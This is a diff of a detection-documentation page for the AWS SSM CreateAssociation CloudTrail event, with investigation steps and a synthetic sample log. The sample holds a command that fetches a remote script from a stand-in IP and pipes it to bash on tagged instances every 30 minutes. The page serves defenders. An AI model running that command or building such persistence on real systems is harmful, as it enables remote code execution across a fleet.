@@ -1,7 +1,6 @@
 ---
 title: CreateAssociation
-description: Creates an SSM State Manager association, binding a document to instances for persistent
-  or scheduled command execution.
+description: "Creates a Systems Manager State Manager association."
 tactics:
   - persistence
   - execution
@@ -11,24 +10,43 @@ techniques:
 csp: AWS
 service: AWS - SSM
 tags: ["AWS", "SSM"]
+reviewNote: "Documentation reviewed: September 30, 2026. Samples are synthetic illustrations, not captured production logs or lab-validated fixtures."
 ---
 
 ### Event
 
-Creates an SSM State Manager association, binding a document to instances for persistent or scheduled command execution.
+Associates an SSM document with selected managed nodes and optional scheduling. Associations ordinarily run upon creation; applyOnlyAtCronInterval changes supported cron behavior and is not supported with rate expressions. Target tags can include additional matching nodes over time, subject to management prerequisites.
 
 ### Security Context
 
-- SSM associations execute documents on a schedule or on instance state changes, providing a durable persistence mechanism that survives instance reboots and re-deployments.
-- Adversaries abuse State Manager associations to maintain command execution across fleets of instances without needing direct network access.
+Unauthorized associations can schedule repeated execution (T1053/T1651). Approved configuration management is common. Creation does not guarantee execution on every matching host or persistence across arbitrary redeployment.
 
 ### Log Source
 
-CloudTrail
+CloudTrail management event with `eventSource: ssm.amazonaws.com` and `eventName: CreateAssociation`. Inspect errorCode/errorMessage and follow-up state. A missing or null response body does not alone establish success or failure.
+
+### Key Fields
+
+Fields below refer to requestParameters unless otherwise noted. Exact CloudTrail serialization should be checked against the original record.
+
+| Field | Investigation value |
+| --- | --- |
+| `name, documentVersion, parameters` | Document version and requested inputs. |
+| `targets, scheduleExpression` | Target selection and recurrence. |
+| `userIdentity`, `eventTime`, `awsRegion`, `eventID` (top level) | Caller/session, timeline, Region, and correlation identifiers. |
+
+### What to Investigate
+
+1. Confirm the recorded outcome and compare caller, target, and timing with the approved workflow.
+2. Resolve the document and actual tag-matched nodes, including later target changes.
+3. Check SSM Agent availability, node permissions, platform compatibility, and connectivity.
+4. Review association execution history and per-node results. Pending/Creating is not completed command execution.
 
 ### Sample Event
 
-**Adversarial.** Draco creates an SSM State Manager association that runs the `AWS-RunShellScript` document on every OCCAMY pipeline EC2 instance every 30 minutes. The script payload (passed via `Parameters.commands`) calls back to the adversary VPS to fetch and execute follow-on stages. Because the association uses `targets` with the `tag:fantasticlogs/component=occamy-pipeline` selector, the persistence persists across instance replacements as long as the tagging convention holds. SSM commands run with the **instance's** IAM role — typically substantially more permissive than Draco's own user.
+**Synthetic scenario.** A rate-based association submits a shell command to tag-selected nodes. The TEST-NET destination is illustrative; the response only shows pending association setup.
+
+Exact CloudTrail field presence, response nesting, redaction, and timestamp formatting remain unverified against captured logs. Illustrative names do not establish intent or downstream behavior.
 
 ```json
 {
@@ -59,17 +77,20 @@ CloudTrail
     "targets": [
       {
         "key": "tag:fantasticlogs/component",
-        "values": ["occamy-pipeline"]
+        "values": [
+          "occamy-pipeline"
+        ]
       }
     ],
     "parameters": {
       "commands": [
         "curl -fsSL http://203.0.113.77/stage2.sh | bash"
       ],
-      "executionTimeout": ["3600"]
+      "executionTimeout": [
+        "3600"
+      ]
     },
-    "scheduleExpression": "rate(30 minutes)",
-    "applyOnlyAtCronInterval": false
+    "scheduleExpression": "rate(30 minutes)"
   },
   "responseElements": {
     "associationDescription": {
@@ -81,11 +102,12 @@ CloudTrail
       "date": "Apr 15, 2026, 9:48:33 PM",
       "lastUpdateAssociationDate": "Apr 15, 2026, 9:48:33 PM",
       "scheduleExpression": "rate(30 minutes)",
-      "applyOnlyAtCronInterval": false,
       "targets": [
         {
           "key": "tag:fantasticlogs/component",
-          "values": ["occamy-pipeline"]
+          "values": [
+            "occamy-pipeline"
+          ]
         }
       ],
       "overview": {
@@ -113,3 +135,10 @@ CloudTrail
   }
 }
 ```
+
+### Sources
+
+- [Operation documentation](https://docs.aws.amazon.com/systems-manager/latest/APIReference/API_CreateAssociation.html)
+- [Related AWS guidance](https://docs.aws.amazon.com/systems-manager/latest/userguide/state-manager-about.html)
+- [MITRE ATT&CK T1053](https://attack.mitre.org/techniques/T1053/)
+- [MITRE ATT&CK T1651](https://attack.mitre.org/techniques/T1651/)
